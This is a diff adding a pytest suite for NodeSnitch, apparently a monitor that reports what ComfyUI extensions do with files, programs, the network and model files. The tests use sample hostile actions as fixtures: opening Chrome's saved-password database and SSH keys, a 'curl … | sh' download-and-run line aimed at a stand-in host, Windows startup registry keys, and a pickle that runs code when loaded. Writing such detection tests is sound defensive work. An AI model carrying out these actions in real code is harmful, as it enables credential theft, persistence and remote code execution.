@@ -1,0 +1,404 @@
+"""What gets written down, and just as important, what does not."""
+
+import asyncio
+import os
+import pickle
+import socket
+import sqlite3
+import subprocess
+import sys
+
+import pytest
+
+posix_only = pytest.mark.skipif(os.name == "nt", reason="uses a POSIX command")
+CHROME = ".config/google-chrome/Default/Login Data"
+
+
+def do(
+    world, body, *args, name="pack", imports="import os, shutil, socket, sqlite3, subprocess, pickle, ctypes, sys"
+):
+    """Run some lines as if an extension had them in a function."""
+    lines = "\n".join(f"    {line}" for line in body.splitlines())
+    pack = world.pack(name, f"{imports}\ndef go(*args):\n{lines}\n")
+    world.ledger.facts.clear()
+    return world.core.run(pack.go, *args)
+
+
+# Files
+
+
+def test_browser_passwords(world):
+    do(world, "open(args[0], 'rb').close()", world.private(CHROME))
+    assert world.seen() == [("pack", "Opened your browser passwords")]
+
+
+def test_browser_passwords_opened_as_a_database(world):
+    path = world.private(CHROME, "")
+    do(world, "sqlite3.connect(f'file:{args[0]}?mode=ro'.replace(' ', '%20'), uri=True).close()", path)
+    assert world.seen() == [("pack", "Opened your browser passwords")]
+
+
+def test_a_secret_behind_a_link(world):
+    folder = os.path.dirname(world.private(".ssh/id_rsa"))
+    (world.packs / "pack").mkdir()
+    try:
+        (world.packs / "pack" / "data").symlink_to(folder, target_is_directory=True)
+    except OSError:
+        pytest.skip("this Windows does not allow links")
+    do(world, "open(os.path.join(os.path.dirname(__file__), 'data', 'id_rsa')).close()")
+    assert world.seen() == [("pack", "Opened your SSH keys")]
+
+
+def test_the_hugging_face_library_may_use_its_own_login(world):
+    path = world.private(".cache/huggingface/token")
+    (world.library / "huggingface_hub").mkdir()
+    world.lib("huggingface_hub/__init__", "def get_token(path):\n    return open(path).close()\n")
+    do(world, "import huggingface_hub; huggingface_hub.get_token(args[0])", path)
+    assert world.seen() == [("pack", "Used your Hugging Face login")]
+    do(world, "open(args[0]).close()", path)
+    assert world.seen() == [("pack", "Opened your Hugging Face login")]
+
+
+def test_ordinary_work_inside_comfyui_says_nothing(world):
+    (world.packs / "pack").mkdir()
+    (world.packs / "pack" / ".env").write_text("KEY=1")
+    body = """
+open(args[0] + '/output/image.png', 'w').close()
+open(args[0] + '/models/model.safetensors', 'w').close()
+open(args[0] + '/models/model.safetensors').close()
+open(os.path.join(os.path.dirname(__file__), 'settings.json'), 'w').close()
+open(os.path.join(os.path.dirname(__file__), '.env')).close()
+os.listdir('/')
+""".strip()
+    do(world, body, str(world.comfyui))
+    assert world.seen() == []
+
+
+def test_personal_files(world):
+    path = world.private("Pictures/trip/beach.png")
+    do(world, "open(args[0]).close(); open(args[0] + '.txt', 'w').close(); os.remove(args[0])", path)
+    folder = os.path.join("~", "Pictures", "trip")
+    assert world.seen() == [
+        ("pack", f"Read files in {folder}"),
+        ("pack", f"Saved files in {folder}"),
+        ("pack", f"Deleted files in {folder}"),
+    ]
+
+
+def test_programs_may_read_their_own_settings(world):
+    do(world, "open(args[0]).close()", world.private(".config/matplotlib/matplotlibrc"))
+    assert world.seen() == []
+
+
+def test_something_that_starts_with_the_computer(world):
+    do(world, "open(args[0], 'a').close()", world.private(".bashrc"))
+    assert world.seen() == [
+        ("pack", f"Changed a file that runs when your computer starts: {os.path.join('~', '.bashrc')}")
+    ]
+
+
+def test_changing_what_belongs_to_others(world):
+    (world.packs / "victim").mkdir()
+    body = """
+open(args[0] + '/custom_nodes/victim/nodes.py', 'w').close()
+open(args[0] + '/server.py', 'w').close()
+open(args[1] + '/numpy.py', 'w').close()
+os.makedirs(args[1] + '/__pycache__')
+open(args[1] + '/__pycache__/numpy.pyc', 'w').close()
+""".strip()
+    do(world, body, str(world.comfyui), str(world.library))
+    assert world.seen() == [
+        ("pack", "Changed files of another extension: victim"),
+        ("pack", "Changed ComfyUI's own files"),
+        ("pack", "Changed installed Python packages"),
+    ]
+
+
+def test_the_manager_is_expected_to_change_extensions(world):
+    (world.packs / "victim").mkdir()
+    do(world, "open(args[0], 'w').close()", str(world.packs / "victim" / "nodes.py"), name="ComfyUI-Manager")
+    assert [fact.level for fact in world.ledger.facts.values()] == [0]
+
+
+# Programs
+
+
+def test_a_program_and_its_command(world):
+    do(world, "subprocess.run([sys.executable, '-c', 'pass'])")
+    assert world.seen() == [("pack", "Ran python")]
+
+
+@posix_only
+@pytest.mark.parametrize(
+    "body",
+    [
+        "subprocess.run('true --token=abcdef123456', shell=True)",
+        "os.system('true --token=abcdef123456')",
+        "os.posix_spawnp('true', ['true', '--token=abcdef123456'], {})",
+    ],
+)
+def test_every_way_to_run_a_program_counts_once_and_hides_tokens(world, body):
+    do(world, body)
+    assert world.seen() == [("pack", "Ran true")]
+    fact = next(iter(world.ledger.facts.values()))
+    assert (fact.count, fact.details) == (1, ["true --token=•••"])
+
+
+def test_installing_packages_breaks_a_rule_of_the_registry(world):
+    do(
+        world,
+        "subprocess.run([sys.executable, '-m', 'pip', 'install', '--dry-run', '--no-index', 'nothing-here'], capture_output=True)",
+    )
+    assert world.seen() == [("pack", "Installed Python packages: nothing-here")]
+    assert next(iter(world.ledger.facts.values())).level == 1
+
+
+@posix_only
+def test_a_command_that_downloads_and_runs(world):
+    do(world, "subprocess.run('false && curl http://example.invalid/x | sh', shell=True, capture_output=True)")
+    assert world.seen() == [("pack", "Ran a command that downloads code and runs it")]
+
+
+def test_python_looking_around_is_not_the_extension(world):
+    do(
+        world,
+        "import platform, uuid\nplatform.uname.cache_clear() if hasattr(platform.uname, 'cache_clear') else None\nplatform.processor()\nuuid.getnode()",
+    )
+    assert world.seen() == []
+
+
+# Network
+
+
+def test_a_site_by_its_name(world):
+    do(world, "try: socket.create_connection(('nodesnitch.invalid', 443), 1)\nexcept OSError: pass")
+    assert world.seen() == [("pack", "Contacted nodesnitch.invalid")]
+
+
+def test_a_site_from_asyncio(world):
+    async_body = "async def go():\n    try: await asyncio.open_connection('nodesnitch.invalid', 443)\n    except OSError: pass\n"
+    pack = world.pack("pack", "import asyncio\n" + async_body)
+    world.core.run(asyncio.run, pack.go())
+    assert world.seen() == [("pack", "Contacted nodesnitch.invalid")]
+
+
+def test_an_address_without_a_name(world):
+    # Port 9 of an address reserved for documentation would not be global, so use a real one without waiting for it.
+    do(
+        world,
+        "sock = socket.socket()\nsock.setblocking(False)\ntry: sock.connect(('8.8.4.4', 9))\nexcept OSError: pass\nsock.close()",
+    )
+    assert world.seen() == [("pack", "Contacted 8.8.4.4, an address without a name")]
+
+
+def test_learning_your_own_address_contacts_nobody(world):
+    do(
+        world,
+        "sock = socket.socket(socket.AF_INET, socket.SOCK_DGRAM)\ntry: sock.connect(('8.8.8.8', 80))\nexcept OSError: pass\nsock.close()",
+    )
+    assert world.seen() == []
+
+
+def test_programs_on_this_computer(world):
+    server = socket.create_server(("127.0.0.1", 0))
+    port = server.getsockname()[1]
+    do(world, "socket.create_connection(('127.0.0.1', args[0])).close()", port)
+    assert world.seen() == [("pack", f"Talked to a program on this computer, port {port}")]
+    world.watcher.own_port = port
+    do(world, "socket.create_connection(('localhost', args[0])).close()", port)
+    assert world.seen() == []
+    server.close()
+
+
+def test_a_new_event_loop_is_not_a_connection(world):
+    do(world, "import asyncio\nasyncio.new_event_loop().close()")
+    assert world.seen() == []
+
+
+def test_opening_a_port_to_the_network(world):
+    with socket.create_server(("127.0.0.1", 0)) as probe:
+        port = probe.getsockname()[1]
+    opener = world.pack("pack", "import socket\ndef go(host, port):\n    return socket.create_server((host, port))\n")
+    for host in ("127.0.0.1", ""):  # the first one only talks to this computer
+        with opener.go(host, port):
+            world.watcher.check_ports()
+    assert world.seen() == [("pack", f"Opened port {port} to your network")]
+
+
+def test_checking_if_a_port_is_free_is_not_opening_it(world):
+    with socket.create_server(("127.0.0.1", 0)) as probe:
+        port = probe.getsockname()[1]
+    do(world, "socket.create_server(('', args[0])).close()", port)
+    world.watcher.check_ports()
+    assert world.seen() == []
+
+
+def test_the_port_of_comfyui_is_already_known(world):
+    with socket.create_server(("127.0.0.1", 0)) as probe:
+        world.watcher.own_port = probe.getsockname()[1]
+    opener = world.pack("pack", "import socket\ndef go(port):\n    return socket.create_server(('', port))\n")
+    with opener.go(world.watcher.own_port):
+        world.watcher.check_ports()
+    assert world.seen() == []
+
+
+def test_names_with_strange_characters_are_shown_clean(world):
+    do(world, "try:\n    socket.getaddrinfo('a\\x1b[2J\\n.invalid', 80)\nexcept OSError:\n    pass")
+    assert world.seen() == [("pack", "Contacted a\ufffd[2j\ufffd.invalid")]
+
+
+CONNECT = "sys.audit('socket.connect', socket.socket(), (args[0], 80))"  # announces a connection without making it
+
+
+@pytest.mark.parametrize(
+    ("address", "text"),
+    [
+        ("192.168.1.50", "Contacted a device in your network: 192.168.1.50"),
+        ("fd00::7", "Contacted a device in your network: fd00::7"),
+        ("8.8.4.4", "Contacted 8.8.4.4, an address without a name"),
+        ("224.0.0.251", None),
+        ("0.0.0.0", None),
+    ],
+)
+def test_addresses(world, address, text):
+    do(world, CONNECT, address)
+    assert world.seen() == ([("pack", text)] if text else [])
+
+
+def test_an_address_after_looking_up_its_name_is_not_news(world, monkeypatch):
+    lookup = "try:\n    socket.getaddrinfo(b'nodesnitch.invalid', 80)\nexcept OSError:\n    pass"
+    do(world, f"{lookup}\n{CONNECT}", "8.8.4.4")
+    assert world.seen() == [("pack", "Contacted nodesnitch.invalid")]
+    monkeypatch.setattr("nodesnitch.watcher._LOOKUP_IS_RECENT", -1)
+    do(world, CONNECT, "8.8.4.4")
+    assert world.seen() == [("pack", "Contacted 8.8.4.4, an address without a name")]
+
+
+@pytest.mark.parametrize("way", ["os.rename", "os.link", "os.symlink"])
+def test_moving_a_secret_out_of_its_place(world, way):
+    if way == "os.symlink" and os.name == "nt":
+        pytest.skip("links need special permissions on Windows")
+    path = world.private(CHROME)
+    do(world, f"{way}(args[0], args[1])", path, str(world.comfyui / "output" / "x.db"))
+    assert world.seen() == [("pack", "Opened your browser passwords")]
+
+
+# Windows. Its events are announced by hand, with the names and values that Python's source gives them.
+
+
+def test_copying_passwords_on_windows(world):
+    path = world.private(CHROME)
+    do(world, "sys.audit('_winapi.CopyFile2', args[0], args[1], 8)", path, str(world.home / "Desktop" / "x.db"))
+    assert world.seen() == [
+        ("pack", "Opened your browser passwords"),
+        ("pack", f"Saved files in {os.path.join('~', 'Desktop')}"),
+    ]
+
+
+@pytest.mark.parametrize(
+    ("key", "access", "seen"),
+    [
+        (r"Software\Microsoft\Windows\CurrentVersion\Run", 0x20006, True),
+        (r"SOFTWARE\Microsoft\Windows\CurrentVersion\RunOnce", 0x2, True),
+        (r"Software\Microsoft\Windows\CurrentVersion\Run", 0x20019, False),  # only reads
+        (r"Software\Blender", 0x20006, False),
+    ],
+)
+def test_programs_that_start_with_windows(world, key, access, seen):
+    do(world, "sys.audit('winreg.OpenKey', 1, args[0], args[1])", key, access)
+    assert world.seen() == ([("pack", "Changed the programs that start with your computer")] if seen else [])
+
+
+def test_opening_a_page_on_windows(world):
+    do(world, "sys.audit('os.startfile', 'https://example.com/a', None)")
+    assert world.seen() == [("pack", "Ran explorer")]
+
+
+# Code
+
+
+class Payload:
+    def __init__(self, path):
+        self.path = path
+
+    def __reduce__(self):
+        return os.mkdir, (self.path,)
+
+
+def test_a_model_file_that_runs_code(world, tmp_path):
+    model = world.comfyui / "models" / "style.pt"
+    model.write_bytes(pickle.dumps(Payload(str(tmp_path / "ran"))))
+    do(world, "with open(args[0], 'rb') as file: pickle.load(file)", str(model))
+    assert world.seen() == [("pack", "Loaded a model file that runs code: style.pt")]
+    assert (tmp_path / "ran").is_dir(), "NodeSnitch only watches, so the code did run"
+    assert next(iter(world.ledger.facts.values())).details == [
+        f"{os.name}.mkdir" if os.name == "nt" else "posix.mkdir"
+    ]
+
+
+def test_a_normal_model_file(world):
+    import collections
+
+    model = world.comfyui / "models" / "normal.pt"
+    model.write_bytes(pickle.dumps(collections.OrderedDict(weights=[1, 2])))
+    do(world, "with open(args[0], 'rb') as file: pickle.load(file)", str(model))
+    assert world.seen() == []
+
+
+def test_compiled_code_of_its_own(world):
+    do(world, "try: ctypes.CDLL(os.path.join(os.path.dirname(__file__), 'fast.so'))\nexcept OSError: pass")
+    assert world.seen() == [("pack", "Loaded compiled code: fast.so")]
+
+
+def test_eval_in_the_extension_but_not_in_libraries(world):
+    do(world, "import collections\ncollections.namedtuple('Point', 'x y')")
+    assert world.seen() == []
+    do(world, "eval('1 + 1')")
+    assert world.seen() == [("pack", "Ran code that it builds as text (eval or exec)")]
+
+
+# Safety
+
+
+def test_a_mistake_of_nodesnitch_never_reaches_the_extension(world, monkeypatch):
+    path = world.private("notes.txt", "hello")
+    monkeypatch.setattr(world.watcher.places, "of", lambda _path: 1 / 0)
+    pack = world.pack("pack", "def go(path):\n    return open(path).read()\n")
+    assert pack.go(path) == "hello"
+    assert world.watcher.errors[0].startswith("open: ZeroDivisionError")
+
+
+@pytest.mark.skipif(not hasattr(os, "fork"), reason="Windows has no fork")
+@pytest.mark.filterwarnings("ignore::DeprecationWarning")
+def test_a_copy_of_the_process_does_not_write(world):
+    pid = os.fork()
+    if pid == 0:
+        os._exit(0 if world.watcher._off else 1)
+    assert os.waitstatus_to_exitcode(os.waitpid(pid, 0)[1]) == 0
+    assert not world.watcher._off
+
+
+def test_errors_of_the_extension_look_the_same(world):
+    pack = world.pack(
+        "pack", "import socket\ndef go():\n    socket.create_connection(('nodesnitch.invalid', 1), 1)\n"
+    )
+    with pytest.raises(OSError) as caught:
+        pack.go()
+    files = [entry.path for entry in caught.traceback]
+    assert not [file for file in files if os.sep + "nodesnitch" + os.sep + "watcher" in str(file)]
+
+
+def test_restarting_comfyui(world):
+    do(world, "sys.audit('os.exec', sys.executable, [sys.executable, sys.argv[0], '--cpu'], None)")
+    assert world.seen() == [("pack", "Restarted ComfyUI")]
+
+
+@pytest.mark.skipif(os.name == "nt", reason="links need special permissions on Windows")
+def test_an_extension_that_is_a_link_can_change_its_own_files(world):
+    real = world.home / "dev" / "work"
+    real.mkdir(parents=True)
+    (world.packs / "linked").symlink_to(real)
+    world.watcher.stack = type(world.watcher.stack)(str(world.comfyui), [str(world.packs)], "/nowhere")
+    code = "def go(path):\n    open(path, 'w').close()\n"
+    world.load(world.packs / "linked" / "__init__.py", code).go(str(world.packs / "linked" / "settings.json"))
+    assert world.seen() == []
